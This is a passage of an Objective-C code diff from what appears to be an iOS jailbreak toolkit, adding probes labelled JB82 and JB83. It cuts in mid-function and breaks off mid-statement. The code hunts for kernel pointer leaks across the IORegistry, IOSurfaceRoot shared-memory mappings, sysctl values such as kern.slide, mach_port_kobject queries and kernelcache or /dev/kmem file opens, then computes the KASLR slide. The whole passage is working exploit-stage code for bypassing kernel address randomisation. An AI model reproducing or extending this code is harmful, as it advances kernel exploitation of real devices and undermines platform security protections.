+                        log([NSString stringWithFormat:@"JB82: !! KPTR_NUM %@", finding]);
+                    }
+                    if ((nv & 0xFFFFFF0000000000ULL) == 0xFFFFFF0000000000ULL && nv != 0xFFFFFFFFFFFFFFFFULL) {
+                        total_kptrs++;
+                        if (!best_leaked) best_leaked = nv;
+                        NSString *finding = [NSString stringWithFormat:@"%@.%@=0x%llx(hi_num)",
+                                             entryName, key, nv];
+                        [kptr_findings addObject:finding];
+                        log([NSString stringWithFormat:@"JB82: !! HI_PTR_NUM %@", finding]);
+                    }
+                } else if ([val isKindOfClass:[NSDictionary class]]) {
+                    NSDictionary *subdict = (NSDictionary *)val;
+                    NSString *subname = [NSString stringWithFormat:@"%@.%@", entryName, key];
+                    for (NSString *sk in subdict) {
+                        id sv = subdict[sk];
+                        if ([sv isKindOfClass:[NSData class]]) {
+                            NSData *sd = (NSData *)sv;
+                            const uint8_t *sb = (const uint8_t *)[sd bytes];
+                            NSUInteger slen = [sd length];
+                            for (NSUInteger off = 0; off + 8 <= slen; off += 8) {
+                                uint64_t qw = 0;
+                                memcpy(&qw, sb + off, 8);
+                                if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                    total_kptrs++;
+                                    if (!best_leaked) best_leaked = qw;
+                                    NSString *finding = [NSString stringWithFormat:@"%@.%@[%lu]=0x%llx",
+                                                         subname, sk, (unsigned long)off, qw];
+                                    [kptr_findings addObject:finding];
+                                    log([NSString stringWithFormat:@"JB82: !! NESTED_KPTR %@", finding]);
+                                }
+                            }
+                        } else if ([sv isKindOfClass:[NSNumber class]]) {
+                            uint64_t nv2 = [(NSNumber *)sv unsignedLongLongValue];
+                            if ((nv2 & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                total_kptrs++;
+                                if (!best_leaked) best_leaked = nv2;
+                                NSString *finding = [NSString stringWithFormat:@"%@.%@=0x%llx",
+                                                     subname, sk, nv2];
+                                [kptr_findings addObject:finding];
+                                log([NSString stringWithFormat:@"JB82: !! NESTED_KPTR_NUM %@", finding]);
+                            }
+                        }
+                    }
+                }
+            }
+        };
+
+        // ── Phase A: Well-known IOService classes ──
+        log(@"JB82: --- Phase A: Well-known IOService classes ---");
+        NSArray *classes = @[
+            @"IOSurfaceRoot", @"IOHIDSystem", @"IOPMrootDomain",
+            @"AppleARMPE", @"IOPlatformExpertDevice",
+            @"AppleARMIODevice", @"IOTimerEventSource",
+            @"IOInterruptController", @"AppleT8103",
+            @"AppleA14", @"AppleSMC", @"AppleEmbeddedNVMeController",
+            @"IONVMeController", @"AppleUSBHostController",
+            @"IOGraphicsAccelerator2", @"AGXAccelerator",
+            @"AppleANE", @"AppleSPU", @"IOSkywalkEthernetInterface"
+        ];
+
+        for (NSString *cls in classes) {
+            if (isr_stopped()) break;
+            void *md = sym_match([cls UTF8String]);
+            if (!md) continue;
+
+            if (sym_getm) {
+                unsigned int iter = 0;
+                int mkr = sym_getm(0, md, &iter);
+                if (mkr == 0 && iter) {
+                    unsigned int entry;
+                    int cls_count = 0;
+                    while ((entry = sym_iternext(iter)) != 0 && cls_count < 10 && !isr_stopped()) {
+                        cls_count++;
+                        total_entries++;
+
+                        char name[256] = {0};
+                        if (sym_regname) sym_regname(entry, name);
+                        NSString *entryName = [NSString stringWithFormat:@"%@/%s", cls, name];
+
+                        void *propsRef = NULL;
+                        int pkr = sym_regprop(entry, &propsRef, NULL, 0);
+                        if (pkr == 0 && propsRef) {
+                            NSDictionary *props = (__bridge NSDictionary *)propsRef;
+                            scanProps(props, entryName);
+                            sym_cfr(propsRef);
+                        }
+
+                        sym_relobj(entry);
+                    }
+                    sym_relobj(iter);
+                    log([NSString stringWithFormat:@"JB82: PA %@ matched=%d entries=%d kptrs=%d",
+                         cls, cls_count, total_entries, total_kptrs]);
+                } else {
+                    log([NSString stringWithFormat:@"JB82: PA %@ no match (kr=0x%x)", cls, (unsigned)mkr]);
+                }
+            } else if (sym_get) {
+                unsigned int entry = sym_get(0, md);
+                if (entry) {
+                    total_entries++;
+                    void *propsRef = NULL;
+                    int pkr = sym_regprop(entry, &propsRef, NULL, 0);
+                    if (pkr == 0 && propsRef) {
+                        NSDictionary *props = (__bridge NSDictionary *)propsRef;
+                        scanProps(props, cls);
+                        sym_cfr(propsRef);
+                    }
+                    sym_relobj(entry);
+                    log([NSString stringWithFormat:@"JB82: PA %@ (single) kptrs=%d", cls, total_kptrs]);
+                }
+            }
+        }
+        log([NSString stringWithFormat:@"JB82: Phase A done: entries=%d props=%d kptrs=%d data=%d nums=%d",
+             total_entries, total_props, total_kptrs, total_data_vals, total_number_vals]);
+        results[@"pA_entries"] = @(total_entries);
+        results[@"pA_kptrs"] = @(total_kptrs);
+
+        // ── Phase B: Root entry traversal ──
+        // Start from IORegistry root and traverse children in IOService plane
+        log(@"JB82: --- Phase B: IORegistry Root Traversal ---");
+        int pB_kptrs_start = total_kptrs;
+
+        if (sym_root && sym_regiter && sym_iternext) {
+            unsigned int root = sym_root(0);
+            if (root) {
+                log([NSString stringWithFormat:@"JB82: Root entry: %u", root]);
+
+                void *rootProps = NULL;
+                int rpkr = sym_regprop(root, &rootProps, NULL, 0);
+                if (rpkr == 0 && rootProps) {
+                    NSDictionary *rp = (__bridge NSDictionary *)rootProps;
+                    scanProps(rp, @"ROOT");
+                    total_entries++;
+                    log([NSString stringWithFormat:@"JB82: Root props: %lu keys", (unsigned long)[rp count]]);
+                    sym_cfr(rootProps);
+                }
+
+                // Traverse first level children
+                unsigned int childIter = 0;
+                int cikr = sym_regiter(root, "IOService", &childIter);
+                if (cikr == 0 && childIter) {
+                    unsigned int child;
+                    int child_count = 0;
+                    while ((child = sym_iternext(childIter)) != 0 && child_count < 50 && !isr_stopped()) {
+                        child_count++;
+                        total_entries++;
+
+                        char cname[256] = {0};
+                        if (sym_regname) sym_regname(child, cname);
+
+                        void *cprops = NULL;
+                        int cpkr = sym_regprop(child, &cprops, NULL, 0);
+                        if (cpkr == 0 && cprops) {
+                            NSDictionary *cd = (__bridge NSDictionary *)cprops;
+                            NSString *cn = [NSString stringWithFormat:@"L1/%s", cname];
+                            scanProps(cd, cn);
+                            sym_cfr(cprops);
+                        }
+
+                        // Traverse second level
+                        unsigned int l2iter = 0;
+                        int l2kr = sym_regiter(child, "IOService", &l2iter);
+                        if (l2kr == 0 && l2iter) {
+                            unsigned int l2child;
+                            int l2count = 0;
+                            while ((l2child = sym_iternext(l2iter)) != 0 && l2count < 20 && !isr_stopped()) {
+                                l2count++;
+                                total_entries++;
+
+                                char l2name[256] = {0};
+                                if (sym_regname) sym_regname(l2child, l2name);
+
+                                void *l2props = NULL;
+                                int l2pkr = sym_regprop(l2child, &l2props, NULL, 0);
+                                if (l2pkr == 0 && l2props) {
+                                    NSDictionary *l2d = (__bridge NSDictionary *)l2props;
+                                    NSString *l2n = [NSString stringWithFormat:@"L2/%s/%s", cname, l2name];
+                                    scanProps(l2d, l2n);
+                                    sym_cfr(l2props);
+                                }
+
+                                // Level 3
+                                unsigned int l3iter = 0;
+                                int l3kr = sym_regiter(l2child, "IOService", &l3iter);
+                                if (l3kr == 0 && l3iter) {
+                                    unsigned int l3child;
+                                    int l3count = 0;
+                                    while ((l3child = sym_iternext(l3iter)) != 0 && l3count < 10 && !isr_stopped()) {
+                                        l3count++;
+                                        total_entries++;
+
+                                        char l3name[256] = {0};
+                                        if (sym_regname) sym_regname(l3child, l3name);
+
+                                        void *l3props = NULL;
+                                        int l3pkr = sym_regprop(l3child, &l3props, NULL, 0);
+                                        if (l3pkr == 0 && l3props) {
+                                            NSDictionary *l3d = (__bridge NSDictionary *)l3props;
+                                            NSString *l3n = [NSString stringWithFormat:@"L3/%s/%s/%s", cname, l2name, l3name];
+                                            scanProps(l3d, l3n);
+                                            sym_cfr(l3props);
+                                        }
+                                        sym_relobj(l3child);
+                                    }
+                                    sym_relobj(l3iter);
+                                }
+
+                                sym_relobj(l2child);
+                            }
+                            sym_relobj(l2iter);
+                        }
+
+                        sym_relobj(child);
+
+                        if (child_count % 10 == 0) {
+                            log([NSString stringWithFormat:@"JB82: PB L1 progress: %d children, %d total entries, %d kptrs",
+                                 child_count, total_entries, total_kptrs]);
+                        }
+                    }
+                    sym_relobj(childIter);
+                    log([NSString stringWithFormat:@"JB82: PB traversed %d L1 children", child_count]);
+                } else {
+                    log([NSString stringWithFormat:@"JB82: PB child iter failed kr=0x%x", (unsigned)cikr]);
+                }
+                sym_relobj(root);
+            } else {
+                log(@"JB82: PB root entry not found");
+            }
+        } else {
+            log(@"JB82: PB missing symbols for tree traversal");
+        }
+
+        int pB_kptrs = total_kptrs - pB_kptrs_start;
+        log([NSString stringWithFormat:@"JB82: Phase B done: entries=%d new_kptrs=%d", total_entries, pB_kptrs]);
+        results[@"pB_entries"] = @(total_entries);
+        results[@"pB_kptrs"] = @(pB_kptrs);
+
+        // ── Phase C: IOPower plane traversal ──
+        log(@"JB82: --- Phase C: IOPower Plane ---");
+        int pC_kptrs_start = total_kptrs;
+
+        if (sym_root && sym_regiter && sym_iternext) {
+            unsigned int root = sym_root(0);
+            if (root) {
+                unsigned int pwIter = 0;
+                int pwkr = sym_regiter(root, "IOPower", &pwIter);
+                if (pwkr == 0 && pwIter) {
+                    unsigned int pwChild;
+                    int pw_count = 0;
+                    while ((pwChild = sym_iternext(pwIter)) != 0 && pw_count < 30 && !isr_stopped()) {
+                        pw_count++;
+                        total_entries++;
+
+                        char pwname[256] = {0};
+                        if (sym_regname) sym_regname(pwChild, pwname);
+
+                        void *pwprops = NULL;
+                        int ppkr = sym_regprop(pwChild, &pwprops, NULL, 0);
+                        if (ppkr == 0 && pwprops) {
+                            NSDictionary *pwd = (__bridge NSDictionary *)pwprops;
+                            NSString *pwn = [NSString stringWithFormat:@"IOPower/%s", pwname];
+                            scanProps(pwd, pwn);
+                            sym_cfr(pwprops);
+                        }
+                        sym_relobj(pwChild);
+                    }
+                    sym_relobj(pwIter);
+                    log([NSString stringWithFormat:@"JB82: PC IOPower: %d entries", pw_count]);
+                } else {
+                    log([NSString stringWithFormat:@"JB82: PC IOPower iter failed kr=0x%x", (unsigned)pwkr]);
+                }
+                sym_relobj(root);
+            }
+        }
+
+        int pC_kptrs = total_kptrs - pC_kptrs_start;
+        log([NSString stringWithFormat:@"JB82: Phase C done: kptrs=%d", pC_kptrs]);
+        results[@"pC_kptrs"] = @(pC_kptrs);
+
+        // ── Phase D: Specific high-value properties ──
+        // Some properties are known to sometimes contain kernel addresses:
+        // "IOPlatformSerialNumber", "board-id", "platform-name", etc.
+        log(@"JB82: --- Phase D: High-Value Property Check ---");
+        int pD_kptrs_start = total_kptrs;
+
+        if (sym_get && sym_match) {
+            void *platmd = sym_match("IOPlatformExpertDevice");
+            if (!platmd) {
+                log(@"JB82: PD IOServiceMatching returned NULL");
+            }
+            unsigned int plat = platmd ? sym_get(0, platmd) : 0;
+            if (plat) {
+                total_entries++;
+                void *platprops = NULL;
+                int ppkr = sym_regprop(plat, &platprops, NULL, 0);
+                if (ppkr == 0 && platprops) {
+                    NSDictionary *pd = (__bridge NSDictionary *)platprops;
+                    log([NSString stringWithFormat:@"JB82: PD Platform: %lu properties", (unsigned long)[pd count]]);
+
+                    for (NSString *key in pd) {
+                        id val = pd[key];
+                        NSString *typeStr = NSStringFromClass([val class]);
+                        if ([val isKindOfClass:[NSData class]]) {
+                            NSData *d = (NSData *)val;
+                            if (d.length <= 64) {
+                                NSMutableString *hexStr = [NSMutableString string];
+                                const uint8_t *b = (const uint8_t *)[d bytes];
+                                for (NSUInteger i = 0; i < d.length && i < 32; i++) {
+                                    [hexStr appendFormat:@"%02x", b[i]];
+                                }
+                                log([NSString stringWithFormat:@"JB82: PD  %@ (%@, %luB) = %@",
+                                     key, typeStr, (unsigned long)d.length, hexStr]);
+                            } else {
+                                log([NSString stringWithFormat:@"JB82: PD  %@ (%@, %luB)",
+                                     key, typeStr, (unsigned long)d.length]);
+                            }
+                        } else if ([val isKindOfClass:[NSNumber class]]) {
+                            log([NSString stringWithFormat:@"JB82: PD  %@ (%@) = %@",
+                                 key, typeStr, val]);
+                        } else if ([val isKindOfClass:[NSString class]]) {
+                            log([NSString stringWithFormat:@"JB82: PD  %@ (%@) = %@",
+                                 key, typeStr, val]);
+                        } else {
+                            log([NSString stringWithFormat:@"JB82: PD  %@ (%@)",
+                                 key, typeStr]);
+                        }
+                    }
+
+                    scanProps(pd, @"Platform");
+                    sym_cfr(platprops);
+                }
+                sym_relobj(plat);
+            } else {
+                log(@"JB82: PD Platform device not found");
+            }
+        }
+
+        int pD_kptrs = total_kptrs - pD_kptrs_start;
+        log([NSString stringWithFormat:@"JB82: Phase D done: kptrs=%d", pD_kptrs]);
+        results[@"pD_kptrs"] = @(pD_kptrs);
+
+        // ── Verdict ──
+        NSString *verdict;
+        if (total_kptrs > 0) {
+            uint64_t slide = 0;
+            if (best_leaked) {
+                uint64_t unslid = 0xFFFFFE0007004000ULL;
+                slide = (best_leaked & ~0x3FFFULL) - unslid;
+            }
+            verdict = [NSString stringWithFormat:@"KASLR_%d_best_0x%llx_slide_0x%llx", total_kptrs, best_leaked, slide];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_KPTR_entries_%d_props_%d_data_%d_nums_%d",
+                       total_entries, total_props, total_data_vals, total_number_vals];
+        }
+
+        results[@"verdict"] = verdict;
+        results[@"total_kptrs"] = @(total_kptrs);
+        results[@"total_entries"] = @(total_entries);
+        results[@"total_props"] = @(total_props);
+        results[@"findings_count"] = @(kptr_findings.count);
+        if (kptr_findings.count > 0) {
+            results[@"findings"] = [kptr_findings componentsJoinedByString:@" | "];
+        }
+        if (best_leaked) results[@"leaked"] = [NSString stringWithFormat:@"0x%llx", best_leaked];
+        log([NSString stringWithFormat:@"JB82: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB82-ioreg-checkpoint.json", results);
+        done(results);
+    });
+}
+
+#pragma mark - JB83: Multi-vector KASLR probe
+
+void iosurface_multi_kaslr_probe(ISRLogBlock log, ISRDoneBlock done) {
+    atomic_store(&g_isr_stop, false);
+    dispatch_async(dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_HIGH, 0), ^{
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        log(@"JB83: === Multi-Vector KASLR Probe ===");
+        log(@"JB83: IOConnectMapMemory + sysctl + mach_port_kobject + kernelcache paths");
+
+        __block int total_kptrs = 0;
+        __block uint64_t best_leaked = 0;
+
+        unsigned int *p_task = (unsigned int *)dlsym(RTLD_DEFAULT, "mach_task_self_");
+        unsigned int task = p_task ? *p_task : 0;
+
+        // ── Phase A: IOConnectMapMemory scan ──
+        log(@"JB83: --- Phase A: IOConnectMapMemory Scan ---");
+
+        typedef void *(*matchfn)(const char *);
+        typedef unsigned int(*getfn)(unsigned int, void *);
+        typedef int(*svc_openfn)(unsigned int, unsigned int, unsigned int, unsigned int *);
+        typedef int(*svc_closefn)(unsigned int);
+        typedef int(*relobjfn)(unsigned int);
+        typedef int(*mapfn)(unsigned int, unsigned int, unsigned int, uint64_t *, uint64_t *, unsigned int);
+        typedef int(*unmapfn)(unsigned int, unsigned int, uint64_t, uint64_t);
+
+        matchfn sym_match = (matchfn)dlsym(RTLD_DEFAULT, "IOServiceMatching");
+        getfn sym_get = (getfn)dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+        svc_openfn sym_svcopen = (svc_openfn)dlsym(RTLD_DEFAULT, "IOServiceOpen");
+        svc_closefn sym_svcclose = (svc_closefn)dlsym(RTLD_DEFAULT, "IOServiceClose");
+        relobjfn sym_relobj = (relobjfn)dlsym(RTLD_DEFAULT, "IOObjectRelease");
+        mapfn sym_map = (mapfn)dlsym(RTLD_DEFAULT, "IOConnectMapMemory64");
+        unmapfn sym_unmap = (unmapfn)dlsym(RTLD_DEFAULT, "IOConnectUnmapMemory64");
+
+        int pA_maps = 0;
+        int pA_kptrs = 0;
+
+        if (sym_match && sym_get && sym_svcopen && sym_map && sym_unmap && sym_svcclose && sym_relobj && task) {
+            void *md = sym_match("IOSurfaceRoot");
+            unsigned int svc = md ? sym_get(0, md) : 0;
+            if (svc) {
+                unsigned int conn = 0;
+                int okr = sym_svcopen(svc, task, 0, &conn);
+                if (okr == 0 && conn) {
+                    for (unsigned int mtype = 0; mtype < 8 && !isr_stopped(); mtype++) {
+                        uint64_t addr = 0;
+                        uint64_t size = 0;
+                        int mkr = sym_map(conn, mtype, task, &addr, &size, 1);
+                        if (mkr == 0 && addr && size > 0) {
+                            pA_maps++;
+                            log([NSString stringWithFormat:@"JB83: PA mapped type=%u addr=0x%llx size=0x%llx", mtype, addr, size]);
+                            uint64_t scan_size = size < 0x10000 ? size : 0x10000;
+                            const uint8_t *base = (const uint8_t *)(uintptr_t)addr;
+                            int type_kptrs = 0;
+                            for (uint64_t off = 0; off + 8 <= scan_size; off += 8) {
+                                uint64_t qw = 0;
+                                memcpy(&qw, base + off, 8);
+                                if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                    type_kptrs++;
+                                    total_kptrs++;
+                                    if (!best_leaked) best_leaked = qw;
+                                    log([NSString stringWithFormat:@"JB83: !! PA KPTR type=%u off=0x%llx val=0x%llx", mtype, off, qw]);
+                                }
+                            }
+                            log([NSString stringWithFormat:@"JB83: PA type=%u scanned=%llu kptrs=%d", mtype, scan_size, type_kptrs]);
+                            sym_unmap(conn, mtype, addr, size);
+                        } else {
+                            log([NSString stringWithFormat:@"JB83: PA type=%u kr=0x%x", mtype, (unsigned)mkr]);
+                        }
+                    }
+                    sym_svcclose(conn);
+                } else {
+                    log([NSString stringWithFormat:@"JB83: PA IOServiceOpen kr=0x%x", (unsigned)okr]);
+                }
+                sym_relobj(svc);
+            } else {
+                log(@"JB83: PA IOSurfaceRoot not found");
+            }
+        } else {
+            log(@"JB83: PA missing symbols");
+        }
+
+        pA_kptrs = total_kptrs;
+        log([NSString stringWithFormat:@"JB83: Phase A done: maps=%d kptrs=%d", pA_maps, pA_kptrs]);
+        results[@"pA_maps"] = @(pA_maps);
+        results[@"pA_kptrs"] = @(pA_kptrs);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── Phase B: sysctl & task_info probes ──
+        log(@"JB83: --- Phase B: sysctl & task_info Probes ---");
+
+        typedef int(*sysctlbynamefn)(const char *, void *, size_t *, void *, size_t);
+        typedef int(*task_infofn)(unsigned int, unsigned int, void *, unsigned int *);
+        typedef unsigned int(*hostselfn)(void);
+        typedef int(*host_infofn)(unsigned int, int, void *, unsigned int *);
+
+        sysctlbynamefn sym_sysctl = (sysctlbynamefn)dlsym(RTLD_DEFAULT, "sysctlbyname");
+        task_infofn sym_taskinfo = (task_infofn)dlsym(RTLD_DEFAULT, "task_info");
+        hostselfn sym_hostself = (hostselfn)dlsym(RTLD_DEFAULT, "mach_host_self");
+        host_infofn sym_hostinfo = (host_infofn)dlsym(RTLD_DEFAULT, "host_info");
+
+        int pB_leaks = 0;
+
+        if (sym_sysctl) {
+            const char *sysctls[] = {
+                "kern.version", "kern.uuid", "kern.bootargs", "kern.bootsessionuuid",
+                "kern.slide", "hw.memsize", "hw.machine", "hw.model",
+                "kern.osversion", "kern.osrelease",
+                "security.mac.amfi.developer_mode_status", NULL
+            };
+            for (int i = 0; sysctls[i] && !isr_stopped(); i++) {
+                char buf[512] = {0};
+                size_t len = sizeof(buf);
+                int ret = sym_sysctl(sysctls[i], buf, &len, NULL, 0);
+                if (ret == 0 && len > 0) {
+                    int is_str = 1;
+                    for (size_t j = 0; j < len - 1; j++) {
+                        if (buf[j] == 0) { is_str = 0; break; }
+                    }
+                    if (is_str && len < 256) {
+                        log([NSString stringWithFormat:@"JB83: PB %s = %s", sysctls[i], buf]);
+                    } else {
+                        NSMutableString *hex = [NSMutableString string];
+                        size_t dumplen = len < 64 ? len : 64;
+                        for (size_t j = 0; j < dumplen; j++) {
+                            [hex appendFormat:@"%02x", (unsigned char)buf[j]];
+                        }
+                        log([NSString stringWithFormat:@"JB83: PB %s (%zuB) = %@", sysctls[i], len, hex]);
+                    }
+                    for (size_t off = 0; off + 8 <= len; off += 8) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, buf + off, 8);
+                        if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            total_kptrs++;
+                            pB_leaks++;
+                            if (!best_leaked) best_leaked = qw;
+                            log([NSString stringWithFormat:@"JB83: !! PB KPTR %s off=%zu val=0x%llx", sysctls[i], off, qw]);
+                        }
+                    }
+                    if (strcmp(sysctls[i], "kern.slide") == 0 && len == 8) {
+                        uint64_t slide = 0;
+                        memcpy(&slide, buf, 8);
+                        if (slide != 0) {
+                            log([NSString stringWithFormat:@"JB83: !! PB kern.slide = 0x%llx", slide]);
+                            pB_leaks++;
+                        }
+                    }
+                } else {
+                    log([NSString stringWithFormat:@"JB83: PB %s DENIED (ret=%d)", sysctls[i], ret]);
+                }
+            }
+        }
+
+        if (sym_taskinfo && task) {
+            struct { uint64_t addr; uint64_t size; int fmt; } dyld_info = {0, 0, 0};
+            unsigned int dcnt = (unsigned int)(sizeof(dyld_info) / sizeof(int));
+            int tikr = sym_taskinfo(task, 17, &dyld_info, &dcnt);
+            if (tikr == 0) {
+                log([NSString stringWithFormat:@"JB83: PB dyld_info addr=0x%llx size=0x%llx fmt=%d",
+                     dyld_info.addr, dyld_info.size, dyld_info.fmt]);
+            } else {
+                log([NSString stringWithFormat:@"JB83: PB task_info(DYLD) kr=0x%x", (unsigned)tikr]);
+            }
+
+            uint64_t vm_buf[64] = {0};
+            unsigned int vm_cnt = (unsigned int)(sizeof(vm_buf) / sizeof(int));
+            tikr = sym_taskinfo(task, 22, vm_buf, &vm_cnt);
+            if (tikr == 0) {
+                log([NSString stringWithFormat:@"JB83: PB vm_info vsize=0x%llx rsize=0x%llx max=0x%llx",
+                     vm_buf[0], vm_buf[1], vm_buf[2]]);
+                for (int vi = 0; vi < 64; vi++) {
+                    if ((vm_buf[vi] & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                        total_kptrs++;
+                        pB_leaks++;
+                        if (!best_leaked) best_leaked = vm_buf[vi];
+                        log([NSString stringWithFormat:@"JB83: !! PB KPTR vm[%d]=0x%llx", vi, vm_buf[vi]]);
+                    }
+                }
+            } else {
+                log([NSString stringWithFormat:@"JB83: PB task_vm_info kr=0x%x", (unsigned)tikr]);
+            }
+        }
+
+        if (sym_hostself && sym_hostinfo) {
+            unsigned int host = sym_hostself();
+            uint64_t hbuf[16] = {0};
+            unsigned int hcnt = (unsigned int)(sizeof(hbuf) / sizeof(int));
+            int hkr = sym_hostinfo(host, 1, hbuf, &hcnt);
+            if (hkr == 0) {
+                log([NSString stringWithFormat:@"JB83: PB host_basic maxcpu=%llu memsize=%llu", hbuf[0], hbuf[1]]);
+            }
+            uint64_t vbuf[32] = {0};
+            unsigned int vcnt = (unsigned int)(sizeof(vbuf) / sizeof(int));
+            hkr = sym_hostinfo(host, 4, vbuf, &vcnt);
+            if (hkr == 0) {
+                for (int vi = 0; vi < 32; vi++) {
+                    if ((vbuf[vi] & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                        total_kptrs++;
+                        pB_leaks++;
+                        if (!best_leaked) best_leaked = vbuf[vi];
+                        log([NSString stringWithFormat:@"JB83: !! PB KPTR hostvm[%d]=0x%llx", vi, vbuf[vi]]);
+                    }
+                }
+            }
+        }
+
+        log([NSString stringWithFormat:@"JB83: Phase B done: leaks=%d", pB_leaks]);
+        results[@"pB_leaks"] = @(pB_leaks);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── Phase C: mach_port_kobject ──
+        log(@"JB83: --- Phase C: mach_port_kobject Scan ---");
+
+        typedef int(*kobjfn)(unsigned int, unsigned int, unsigned int *, uint64_t *);
+        typedef int(*kobjdescfn)(unsigned int, unsigned int, unsigned int *, uint64_t *, char *);
+
+        kobjfn sym_kobj = (kobjfn)dlsym(RTLD_DEFAULT, "mach_port_kobject");
+        kobjdescfn sym_kobjdesc = (kobjdescfn)dlsym(RTLD_DEFAULT, "mach_port_kobject_description");
+
+        int pC_kptrs = 0;
+        int pC_ports = 0;
+        int pC_responded = 0;
+
+        if (sym_kobj || sym_kobjdesc) {
+            unsigned int test_ports[48];
+            int nports = 0;
+            test_ports[nports++] = task;
+            if (sym_hostself) test_ports[nports++] = sym_hostself();
+            for (unsigned int pn = 0x103; pn < 0x3003 && nports < 48; pn += 0x100) {
+                test_ports[nports++] = pn;
+            }
+
+            for (int pi = 0; pi < nports && !isr_stopped(); pi++) {
+                unsigned int port = test_ports[pi];
+                pC_ports++;
+
+                if (sym_kobjdesc) {
+                    unsigned int otype = 0;
+                    uint64_t oaddr = 0;
+                    char desc[512] = {0};
+                    int kkr = sym_kobjdesc(task, port, &otype, &oaddr, desc);
+                    if (kkr == 0) {
+                        pC_responded++;
+                        if (oaddr && (oaddr & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            total_kptrs++;
+                            pC_kptrs++;
+                            if (!best_leaked) best_leaked = oaddr;
+                            log([NSString stringWithFormat:@"JB83: !! PC KPTR port=0x%x type=%u addr=0x%llx desc=%s",
+                                 port, otype, oaddr, desc]);
+                        } else if (oaddr != 0) {
+                            log([NSString stringWithFormat:@"JB83: PC port=0x%x type=%u addr=0x%llx desc=%s",
+                                 port, otype, oaddr, desc]);
+                        } else if (desc[0]) {
+                            log([NSString stringWithFormat:@"JB83: PC port=0x%x type=%u addr=REDACTED desc=%s",
+                                 port, otype, desc]);
+                        }
+                    }
+                } else if (sym_kobj) {
+                    unsigned int otype = 0;
+                    uint64_t oaddr = 0;
+                    int kkr = sym_kobj(task, port, &otype, &oaddr);
+                    if (kkr == 0) {
+                        pC_responded++;
+                        if (oaddr && (oaddr & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            total_kptrs++;
+                            pC_kptrs++;
+                            if (!best_leaked) best_leaked = oaddr;
+                            log([NSString stringWithFormat:@"JB83: !! PC KPTR port=0x%x type=%u addr=0x%llx",
+                                 port, otype, oaddr]);
+                        } else if (oaddr != 0) {
+                            log([NSString stringWithFormat:@"JB83: PC port=0x%x type=%u addr=0x%llx", port, otype, oaddr]);
+                        }
+                    }
+                }
+            }
+        } else {
+            log(@"JB83: PC mach_port_kobject not found");
+        }
+
+        log([NSString stringWithFormat:@"JB83: Phase C done: probed=%d responded=%d kptrs=%d", pC_ports, pC_responded, pC_kptrs]);
+        results[@"pC_ports"] = @(pC_ports);
+        results[@"pC_responded"] = @(pC_responded);
+        results[@"pC_kptrs"] = @(pC_kptrs);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── Phase D: Kernelcache & system file probing ──
+        log(@"JB83: --- Phase D: Kernelcache Path Probing ---");
+
+        typedef int(*file_openfn)(const char *, int);
+        typedef int(*file_closefn)(int);
+        typedef long(*file_readfn)(int, void *, unsigned long);
+        typedef long(*file_seekfn)(int, long, int);
+        typedef int(*file_statfn)(const char *, void *);
+
+        file_openfn sym_fopen = (file_openfn)dlsym(RTLD_DEFAULT, "open");
+        file_closefn sym_fclose = (file_closefn)dlsym(RTLD_DEFAULT, "close");
+        file_readfn sym_fread = (file_readfn)dlsym(RTLD_DEFAULT, "read");
+        file_seekfn sym_fseek = (file_seekfn)dlsym(RTLD_DEFAULT, "lseek");
+        file_statfn sym_fstat = (file_statfn)dlsym(RTLD_DEFAULT, "stat");
+
+        NSArray *kc_paths = @[
+            @"/System/Library/Caches/com.apple.kernelcaches/kernelcache",
+            @"/System/Library/Caches/com.apple.kernelcaches/kernelcache.release.t8110",
+            @"/usr/standalone/firmware/kernelcache",
+            @"/System/Library/KernelCollections/BootKernelExtensions.kc",
+            @"/System/Library/KernelCollections/SystemKernelExtensions.kc",
+            @"/System/Library/KernelCollections/AuxiliaryKernelExtensions.kc",
+            @"/System/Library/PrelinkedKernels/prelinkedkernel",
+            @"/System/Library/Caches/com.apple.dyld/dyld_shared_cache_arm64e",
+            @"/usr/lib/dyld",
+            @"/System/Library/Caches/com.apple.xpc/sdk.dylib",
+            @"/private/preboot/active",
+            @"/dev/kmem",
+            @"/dev/mem"
+        ];
+
+        int pD_found = 0;
+        int pD_readable = 0;
+
+        for (NSString *path in kc_paths) {
+            if (isr_stopped()) break;
+            uint8_t statbuf[256] = {0};
+            int sr = sym_fstat ? sym_fstat([path UTF8String], statbuf) : -1;
+
+            if (sym_fopen) {
+                int fd = sym_fopen([path UTF8String], 0);
+                if (fd >= 0) {
+                    pD_found++;
+                    uint8_t hdr[16] = {0};
+                    long nread = sym_fread ? sym_fread(fd, hdr, 16) : 0;
+                    long fsize = 0;
+                    if (sym_fseek) fsize = sym_fseek(fd, 0, 2);
+
+                    uint32_t magic = 0;
+                    if (nread >= 4) memcpy(&magic, hdr, 4);
+                    NSMutableString *hexhdr = [NSMutableString string];
+                    for (int hi = 0; hi < (int)nread && hi < 16; hi++) {
+                        [hexhdr appendFormat:@"%02x", hdr[hi]];
+                    }
+
+                    NSString *magicName = @"unknown";
+                    if (magic == 0xFEEDFACF) magicName = @"MachO64";
+                    else if (magic == 0xBEBAFECA) magicName = @"FAT";
+                    else if (magic == 0x30544449) magicName = @"IMG4(0DIT)";
+                    else if (magic == 0x64796C64) magicName = @"dyld_cache";
+
+                    if (nread > 0) {
+                        pD_readable++;
+                        log([NSString stringWithFormat:@"JB83: !! PD OPEN %@ fd=%d size=%ld magic=0x%x(%@) hdr=%@",
